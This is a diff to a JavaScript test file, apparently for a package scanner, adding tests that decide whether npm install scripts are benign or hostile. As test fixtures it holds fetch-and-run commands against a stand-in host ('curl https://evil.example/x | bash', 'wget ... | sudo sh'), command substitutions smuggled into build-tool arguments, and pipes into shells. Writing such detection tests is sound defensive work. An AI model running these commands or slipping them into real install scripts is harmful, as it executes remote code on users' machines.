@@ -14,7 +14,7 @@ import { loadRules, runRuleTests } from "../src/rules.js";
 import { verdictDisplayLine } from "../src/format.js";
 import { scoreEvidence, verdictFor } from "../src/score.js";
 import { isPrivateAddress } from "../src/ssrf.js";
-import { networkScriptReason } from "../src/text.js";
+import { isBenignInstallScript, networkScriptReason } from "../src/text.js";
 import { selectFiles } from "../src/checks/github.js";
 import { defaultRulesDir } from "../src/deps.js";
 
@@ -147,6 +147,75 @@ describe("lookalikes and typosquats", () => {
     expect(networkScriptReason("node -e \"console.error('PowerShell: . ./activate.ps1')\"")).toBeNull();
     expect(networkScriptReason("powershell -enc QQ==")).toBe("downloads via a shell tool");
     expect(networkScriptReason("curl https://evil.example/x | bash")).toBe("downloads via a shell tool");
+  });
+});
+
+describe("install scripts", () => {
+  it("treats common native-addon bootstraps as benign", () => {
+    const benign = [
+      "node-gyp rebuild",
+      "node-gyp rebuild --release",
+      "prebuild-install || node-gyp rebuild",
+      "node-pre-gyp install --fallback-to-build",
+      "cmake-js compile",
+      "sh -c 'node-gyp rebuild'",
+      "sh -c 'prebuild-install && node-gyp rebuild'",
+      "husky install",
+      "opencollective-postinstall",
+    ];
+    for (const script of benign) {
+      expect(networkScriptReason(script)).toBeNull();
+    }
+  });
+
+  it("does not allowlist package-owned JavaScript by filename", () => {
+    expect(isBenignInstallScript("node scripts/install.js")).toBe(false);
+    expect(networkScriptReason("node scripts/install.js")).toBeNull();
+  });
+
+  it("refuses a benign command carrying a URL or a substitution", () => {
+    const smuggled = [
+      "prebuild-install --tag-prefix=https://evil.example/x",
+      "node-gyp rebuild $(curl https://evil.example/x)",
+      "node-gyp rebuild `id`",
+      "prebuild-install --x=<(curl https://evil.example/x)",
+      "prebuild-install --x=$'\\x72\\x75\\x6e'",
+    ];
+    for (const script of smuggled) {
+      expect(isBenignInstallScript(script)).toBe(false);
+      expect(networkScriptReason(script)).not.toBeNull();
+    }
+  });
+
+  it("still flags a network install hidden inside a benign-looking chain", () => {
+    const hostile = [
+      "curl https://evil.example/x | bash",
+      "prebuild-install || curl https://evil.example/x | bash",
+      "node-gyp rebuild && curl https://evil.example/x | sh",
+      "sh -c 'curl https://evil.example/x | bash'",
+      "prebuild-install | sh",
+      "prebuild-install | /bin/sh",
+      "node-gyp-build | /usr/bin/env node",
+      "prebuild-install | pwsh",
+      "prebuild-install | powershell",
+      "prebuild-install | cmd.exe",
+      "prebuild-install | /bin/busybox sh",
+      "echo payload |& sh",
+      "wget -qO- https://evil.example/x | sudo sh",
+    ];
+    for (const script of hostile) {
+      expect(networkScriptReason(script)).not.toBeNull();
+    }
+    expect(networkScriptReason("prebuild-install | pwsh")).toBe("pipes into an interpreter");
+    expect(networkScriptReason("prebuild-install | cmd.exe")).toBe("pipes into an interpreter");
+  });
+
+  it("splits single ampersands between commands but treats || as logical-or", () => {
+    expect(isBenignInstallScript("prebuild-install || node-gyp rebuild")).toBe(true);
+    expect(networkScriptReason("prebuild-install & node-gyp rebuild")).toBeNull();
+    expect(networkScriptReason("prebuild-install & curl https://evil.example/x | bash")).not.toBeNull();
+    expect(networkScriptReason("prebuild-install || node-gyp rebuild")).toBeNull();
+    expect(networkScriptReason("prebuild-install --x=1&curl https://evil.example/x | bash")).not.toBeNull();
   });
 });
 
